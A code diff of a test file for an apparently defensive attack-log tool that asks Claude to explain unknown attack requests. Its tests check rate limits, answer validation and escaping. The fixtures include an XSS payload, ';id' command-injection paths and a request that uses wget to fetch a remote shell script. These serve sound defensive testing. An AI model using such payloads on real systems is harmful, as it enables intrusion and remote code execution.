@@ -3,14 +3,14 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { DatabaseSync } from "node:sqlite";
-import { forgetPayloads, keepPayload, payloads, readPayloads } from "../src/payloads.js";
-import { cleanedOf, judge, noteUnknown, normalizeUnknown, readGuesses, requestFor, UNKNOWN_LIMITS } from "../src/unknown.js";
+import { forgetPayloads, groupPayloads, keepPayload, payloads, readPayloads } from "../src/payloads.js";
+import { cleanedOf, judge, noteUnknown, normalizeUnknown, readGuesses, requestFor, UNKNOWN_LIMITS, whyOpen } from "../src/unknown.js";
 import { readPayload } from "../src/payloads.js";
 import { KEYS } from "../src/store.js";
 import { research } from "../src/research.js";
 import { readSpend } from "../src/spend.js";
 
-const NOW = Date.UTC(2027, 0, 5, UNKNOWN_LIMITS.hour, 17);
+const NOW = Date.UTC(2027, 0, 5, 5, 17);
 const EVIL = '"><img src=x onerror=alert(1)>';
 function d1() {
   const db = new DatabaseSync(":memory:");
@@ -55,19 +55,18 @@ async function world({ sent, on = true, docs = {}, env = {}, answer, status = 20
   return w;
 }
 const results = (...urls) => [{ type: "web_search_tool_result", content: urls.map((url) => ({ url })) }];
-const good = { kind: "command", product: "Frobnik routers", would_have_done: "load", cve: "CVE-2020-12345", source_urls: ["https://nvd.nist.gov/vuln/detail/CVE-2020-12345"], injection_suspected: false };
+const good = { kind: "command", product: "Frobnik routers", explanation: "It makes the router load a program.", confidence: "high", would_have_done: "load", cve: "CVE-2020-12345", source_urls: ["https://nvd.nist.gov/vuln/detail/CVE-2020-12345"], injection_suspected: false };
 const first = (w) => Object.values(w.doc().seen)[0];
 
-test("nothing is asked until it is switched on, without a key, at another hour or over the budget", async () => {
+test("nothing is asked until it is switched on, without a key or over the budget", async () => {
   const month = "2027-01";
-  for (const [change, says, at] of [
+  for (const [change, says] of [
     [{ on: false }, "switched off"],
     [{ env: { LABYRINTH_CLAUDE_KEY: "" } }, "not set up, skipped"],
-    [{}, "not now", NOW + 3600000],
     [{ docs: { [KEYS.inbox]: { v: 1, research: { month, spentUsd: 11 } }, [KEYS.names]: { v: 1, month, spentUsd: 9 } } }, "This month's limit of $20.00 is used up. Skipped"],
   ]) {
     const w = await world(change);
-    assert.equal(await w.go(at || NOW), says);
+    assert.equal(await w.go(), says);
     assert.equal(w.calls.length, 0);
   }
 });
@@ -76,26 +75,30 @@ test("an unknown attack is asked about once, and the answer is a guess", async (
   const w = await world();
   assert.match(await w.go(), /^done: asked about 1, 1 guesses/);
   const one = first(w);
-  assert.deepEqual([one.state, one.goes, one.did, one.cve], ["guess", "Frobnik routers", "load", "CVE-2020-12345"]);
+  assert.deepEqual([one.state, one.goes, one.what, one.sure, one.did, one.cve], ["guess", "Frobnik routers", good.explanation, "high", "load", "CVE-2020-12345"]);
   assert.ok((await readSpend(w.env, NOW)).kinds.attacks.usd > 0);
-  assert.equal(await w.go(), "already ran today");
-  assert.equal(await w.go(NOW + 86400000), "nothing unknown");
+  assert.equal(await w.go(NOW + 3600000), "nothing unknown");
   assert.equal(w.calls.length, 1);
 });
 
-test("a day has an end, the most seen go first, and what is explained or one person's is left out", async () => {
+test("a few an hour until all are asked, the most seen go first, and what is explained or one person's is left out", async () => {
   const sent = Array.from({ length: 9 }, (_, i) => [`/cgi-bin/${"abcdefghi"[i]}zz?x=;id`, null, i + 1]);
   const w = await world({ sent: [["/contact-us", "a note by somebody", 1], ["/login", "username=admin&password=admin", 9], ...sent] });
-  assert.match(await w.go(), new RegExp(`asked about ${UNKNOWN_LIMITS.perDay}`));
+  assert.match(await w.go(), new RegExp(`asked about ${UNKNOWN_LIMITS.perRun}`));
   const text = w.calls[0].messages[0].content[0].text;
   assert.ok(text.includes("izz") && !text.includes("azz") && !text.includes("somebody") && !text.includes("username"));
+  while (!/nothing/.test(await w.go(NOW + 3600000 * w.calls.length)));
+  assert.equal(w.calls.length, Math.ceil(9 / UNKNOWN_LIMITS.perRun));
+  assert.ok(!w.calls.some((call) => JSON.stringify(call.messages).includes("somebody")));
 });
 
 test("a refused or failed call costs no more that day and can be tried on another", async () => {
   const w = await world({ status: 400 });
   assert.match(await w.go(), /^blocked/);
   assert.deepEqual(w.doc().seen, {});
-  assert.equal(await w.go(), "already ran today");
+  assert.equal(await w.go(NOW + 3600000), "held until tomorrow");
+  assert.equal(w.calls.length, 1);
+  assert.match(await w.go(NOW + 86400000), /^blocked/);
 });
 
 test("no password, address or site leaves, and the text cannot close its tag", async () => {
@@ -140,7 +143,7 @@ test("nothing private leaves where it stands in an unusual place", async () => {
 
 test("a question that was paid for and got no answer is asked twice at most", async () => {
   const w = await world({ stop: "max_tokens" });
-  for (let day = 0; day < 5; day++) await w.go(NOW + day * 86400000);
+  for (let hour = 0; hour < 5; hour++) await w.go(NOW + hour * 3600000);
   assert.equal(w.calls.length, 2);
   assert.equal(first(w).state, "failed");
 });
@@ -158,8 +161,13 @@ test("an answer is checked field by field", () => {
   const read = (change, urls = good.source_urls) => readGuesses(JSON.stringify({ answers: [{ request_id: "r1", ...good, ...change }] }), ["7"], [{ content: results(...urls) }]).findings["7"];
   assert.equal(read({}).cve, "CVE-2020-12345");
   assert.equal(read({ cve: "CVE-2020-99999" }).cve, "", "a number without its own page");
-  assert.deepEqual(read({}, []), { state: "nothing" }, "a source no search returned");
-  assert.deepEqual(read({ source_urls: ["https://evil.example/a"] }, ["https://evil.example/a"]), { state: "nothing" });
+  // Without a source it keeps what it says of the request, as a hunch, and names no product.
+  const hunch = { state: "guess", kind: "command", goes: "", what: good.explanation, sure: "low", did: "load", cve: "", sources: [] };
+  assert.deepEqual(read({}, []), hunch, "a source no search returned");
+  assert.deepEqual(read({ source_urls: ["https://evil.example/a"] }, ["https://evil.example/a"]), hunch);
+  assert.deepEqual(read({ explanation: null }, []), { state: "nothing" });
+  assert.ok(!/[<>]/.test(read({ explanation: EVIL.repeat(30) }).what) && read({ explanation: "x".repeat(900) }).what.length === 400);
+  assert.equal(read({ confidence: EVIL }).sure, "low");
   assert.deepEqual(read({ injection_suspected: true }), { state: "steered" });
   assert.deepEqual(read({ injection_suspected: undefined }), { state: "steered" });
   const odd = read({ kind: EVIL, would_have_done: "constructor", product: EVIL.repeat(9) });
@@ -182,6 +190,8 @@ test("the page shows a guess as a guess until the owner says otherwise", async (
   };
   const html = await (await open()).text();
   assert.match(html, /A guess by Claude/);
+  assert.match(html, /It makes the router load a program\. Aimed at Frobnik routers\./);
+  assert.match(html, /How sure: high\./);
   assert.match(html, /Possibly <code>CVE-2020-12345<\/code>, not confirmed/);
   assert.match(html, /Mark as wrong/);
   assert.equal((await open({ id, word: "right" })).status, 303);
@@ -190,6 +200,20 @@ test("the page shows a guess as a guess until the owner says otherwise", async (
   assert.ok(!(await (await open()).text()).includes("Frobnik"));
   assert.match(await judge(w.env, "__proto__", "right"), /not here/);
   assert.equal(await w.go(NOW + 86400000), "nothing unknown", "one marked as wrong is not asked about again");
+  assert.match(await (await open()).text(), /you marked the guess as wrong/);
+});
+
+test("the page says why something is not explained yet", async () => {
+  const w = await world({ sent: [["/cgi-bin/zz?x=;wget+http://192.0.2.7/a.sh", null]] });
+  const [row] = groupPayloads(await readPayloads(w.env), [{ id: 1, ip: "203.0.113.1", n: 1, ms: 5, last: NOW / 1000 }, { id: 1, ip: "203.0.113.2", n: 1, ms: 5, last: NOW / 1000 }]);
+  const why = (one, on = true, g = row) => whyOpen(g, one, on);
+  assert.match(why(null), /within the hour/);
+  assert.equal(why(null, false), "");
+  assert.match(why({ state: "private" }), /could not be cleaned/);
+  assert.match(why({ state: "failed", tries: 1 }), /asked once more/);
+  assert.match(why({ state: "failed", tries: 2 }), /two tries/);
+  assert.match(why(null, true, { ...row, kind: "other", ips: new Map() }), /somebody's own words/);
+  assert.equal(why(null, true, { ...row, kind: "look" }), "");
 });
 
 test("damaged documents are read as nothing", () => {
